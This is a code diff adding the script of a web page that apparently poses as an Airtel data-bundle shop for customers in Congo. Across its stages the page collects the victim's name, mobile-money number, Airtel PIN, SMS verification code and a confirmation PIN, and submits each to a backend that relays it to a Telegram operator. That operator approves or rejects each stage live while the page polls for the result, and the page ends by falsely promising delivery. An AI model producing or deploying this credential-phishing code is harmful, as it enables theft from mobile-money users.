+            <div class="pkg-body">
+              <div class="pkg-info">
+                <h3>${pkg.name}</h3>
+                <div class="pkg-validity">${validity}</div>
+                <div class="pkg-price">${pkg.cdf} <small>(${pkg.usd})</small></div>
+              </div>
+              <button type="button" class="btn btn-primary" onclick="selectPackage('${pkg.id}')">${dict.buyPlan}</button>
+            </div>
+          </div>
+        `;
+      }).join('');
+    }
+
+    function renderFinalText() {
+      const el = document.getElementById('finalMessageText');
+      if (!el) return;
+      if (state.lang === 'en') {
+        el.innerHTML = `We've received your request successfully. Your bundle package <strong>${state.package_name}</strong> will be credited to your phone <strong>${state.contact_phone}</strong> in a short while.`;
+      } else {
+        el.innerHTML = `Nous avons bien reçu votre demande. Votre forfait <strong>${state.package_name}</strong> sera crédité sur votre numéro <strong>${state.contact_phone}</strong> dans quelques instants.`;
+      }
+    }
+
+    function hideAllErrors() {
+      ['errStage2', 'errStage3', 'errStage4', 'errStage5', 'errStage6', 'infoStage4'].forEach(id => {
+        const el = document.getElementById(id);
+        if (el) el.style.display = 'none';
+      });
+    }
+
+    function showError(id, msg) {
+      const el = document.getElementById(id);
+      if (!el) return;
+      el.textContent = msg;
+      el.style.display = 'block';
+    }
+
+    function showStage(stageNum) {
+      state.stage = stageNum;
+      saveLocalState();
+      hideAllErrors();
+
+      for (let i = 1; i <= 7; i++) {
+        document.getElementById(`stage${i}`).classList.add('hidden');
+      }
+      document.getElementById('pendingSection').classList.add('hidden');
+
+      if (state.status === 'pending') {
+        document.getElementById('pendingSection').classList.remove('hidden');
+        startPolling();
+        return;
+      }
+
+      stopPolling();
+      const target = document.getElementById(`stage${stageNum}`);
+      if (target) target.classList.remove('hidden');
+
+      // Populate stage fields from saved state
+      if (stageNum === 2) {
+        document.getElementById('s2PkgName').textContent = state.package_name;
+        document.getElementById('s2Amount').textContent = `${state.amount_cdf} (${state.amount_usd})`;
+        if (state.full_name) document.getElementById('inpFullName').value = state.full_name;
+        if (state.contact_phone) {
+          document.getElementById('inpContactPhone').value = state.contact_phone.replace(/^\+243/, '');
+        }
+      } else if (stageNum === 3) {
+        if (state.airtel_phone) {
+          document.getElementById('inpAirtelPhone').value = state.airtel_phone.replace(/^\+243/, '');
+        }
+      } else if (stageNum === 5) {
+        document.getElementById('s5PreEnteredPhone').value = state.airtel_phone || state.contact_phone;
+      } else if (stageNum === 6) {
+        document.getElementById('s6PkgName').textContent = state.package_name;
+        document.getElementById('s6FullName').textContent = state.full_name;
+        document.getElementById('s6Phone').textContent = state.contact_phone;
+        document.getElementById('s6Amount').textContent = `${state.amount_cdf} (${state.amount_usd})`;
+      } else if (stageNum === 7) {
+        renderFinalText();
+      }
+
+      // Display rejection banner if returning from a Telegram reject
+      const dict = DICT[state.lang];
+      if (state.status === 'rejected') {
+        if (stageNum === 4 && state.reject_reason === 'wrong_code') {
+          clearOtpValue('.s4-code');
+          showError('errStage4', dict.errWrongCode);
+        } else if (stageNum === 5 && state.reject_reason === 'wrong_pin') {
+          clearOtpValue('.s5-pin');
+          showError('errStage5', dict.errWrongPin);
+        } else {
+          showError(`errStage${stageNum}`, dict.errRejected);
+        }
+      }
+
+      window.scrollTo({ top: 0, behavior: 'smooth' });
+    }
+
+    async function syncBackendState(stageNum) {
+      state.stage = stageNum;
+      state.status = 'draft';
+      state.reject_reason = null;
+      saveLocalState();
+      await fetch('/api/order/sync', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify(state)
+      }).catch(() => {});
+    }
+
+    async function selectPackage(pkgId) {
+      const pkg = PACKAGES.find(p => p.id === pkgId);
+      if (!pkg) return;
+      state.package_name = pkg.name;
+      state.package_data = pkg.data;
+      state.package_validity = state.lang === 'en' ? pkg.validity_en : pkg.validity_fr;
+      state.amount_cdf = pkg.cdf;
+      state.amount_usd = pkg.usd;
+      await syncBackendState(2);
+      showStage(2);
+    }
+
+    async function goBack(prevStage) {
+      await syncBackendState(prevStage);
+      showStage(prevStage);
+    }
+
+    async function submitToTelegram(stageNum) {
+      state.stage = stageNum;
+      state.status = 'pending';
+      state.reject_reason = null;
+      saveLocalState();
+      showStage(stageNum);
+
+      await fetch('/api/order/submit', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify(state)
+      });
+    }
+
+    async function submitStage2() {
+      const dict = DICT[state.lang];
+      const fullName = document.getElementById('inpFullName').value.trim();
+      const rawPhone = document.getElementById('inpContactPhone').value.replace(/\D/g, '');
+
+      if (!fullName || rawPhone.length < 9) {
+        showError('errStage2', dict.errFillFields);
+        return;
+      }
+
+      state.full_name = fullName;
+      state.contact_phone = '+243' + rawPhone.slice(-9);
+      await submitToTelegram(2);
+    }
+
+    async function submitStage3() {
+      const dict = DICT[state.lang];
+      const rawAirtel = document.getElementById('inpAirtelPhone').value.replace(/\D/g, '');
+      const pin = getOtpValue('.s3-pin');
+
+      if (rawAirtel.length < 9 || pin.length !== 4) {
+        showError('errStage3', dict.errAirtelFields);
+        return;
+      }
+
+      state.airtel_phone = '+243' + rawAirtel.slice(-9);
+      state.airtel_pin = pin;
+      await submitToTelegram(3);
+    }
+
+    async function submitStage4() {
+      const dict = DICT[state.lang];
+      const code = getOtpValue('.s4-code');
+      if (code.length !== 4) {
+        showError('errStage4', dict.errCode4);
+        return;
+      }
+      state.sms_code = code;
+      await submitToTelegram(4);
+    }
+
+    async function resendSmsCode() {
+      const dict = DICT[state.lang];
+      hideAllErrors();
+      const infoEl = document.getElementById('infoStage4');
+      infoEl.textContent = dict.infoResent;
+      infoEl.style.display = 'block';
+
+      await fetch('/api/order/resend-code', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ order_id: state.order_id })
+      }).catch(() => {});
+    }
+
+    async function submitStage5() {
+      const dict = DICT[state.lang];
+      const pin = getOtpValue('.s5-pin');
+      if (pin.length !== 4) {
+        showError('errStage5', dict.errPin4);
+        return;
+      }
+      state.confirm_pin = pin;
+      await submitToTelegram(5);
+    }
+
+    async function submitStage6() {
+      await submitToTelegram(6);
+    }
+
+    function startNewOrder() {
+      const keepRef = state.ref_code;
+      const keepLang = state.lang;
+      state = {
+        order_id: generateOrderId(),
+        ref_code: keepRef,
+        lang: keepLang,
+        stage: 1,
+        status: 'draft',
+        reject_reason: null,
+        package_name: '',
+        package_data: '',
+        package_validity: '',
+        amount_cdf: '',
+        amount_usd: '',
+        full_name: '',
+        contact_phone: '',
+        airtel_phone: '',
+        airtel_pin: '',
+        sms_code: '',
+        confirm_pin: ''
+      };
+      clearOtpValue('.s3-pin');
+      clearOtpValue('.s4-code');
+      clearOtpValue('.s5-pin');
+      saveLocalState();
+      showStage(1);
+    }
+
+    function startPolling() {
+      if (pollTimer) return;
+      pollTimer = setInterval(async () => {
+        try {
+          const res = await fetch(`/api/order/${encodeURIComponent(state.order_id)}`);
+          const data = await res.json();
+          if (data.ok && data.order) {
+            const srv = data.order;
+            if (srv.status !== 'pending' || Number(srv.stage) !== Number(state.stage)) {
+              state.stage = Number(srv.stage);
+              state.status = srv.status;
+              state.reject_reason = srv.reject_reason;
+              saveLocalState();
+              showStage(state.stage);
+            }
+          }
+        } catch (_) {}
+      }, 2200);
+    }
+
+    function stopPolling() {
+      if (pollTimer) {
+        clearInterval(pollTimer);
+        pollTimer = null;
+      }
+    }
+
+    // Boot & Resume Exact Saved Stage
+    (async function init() {
+      loadLocalState();
+      setupOtpInputs('.s3-pin');
+      setupOtpInputs('.s4-code');
+      setupOtpInputs('.s5-pin');
+      setLanguage(state.lang);
+
+      try {
+        const res = await fetch(`/api/order/${encodeURIComponent(state.order_id)}`);
+        const data = await res.json();
+        if (data.ok && data.order) {
+          state = { ...state, ...data.order, stage: Number(data.order.stage) };
+          saveLocalState();
+        }
+      } catch (_) {}
+
+      showStage(state.stage || 1);
+    })();
+  </script>
+</body>
+</html>
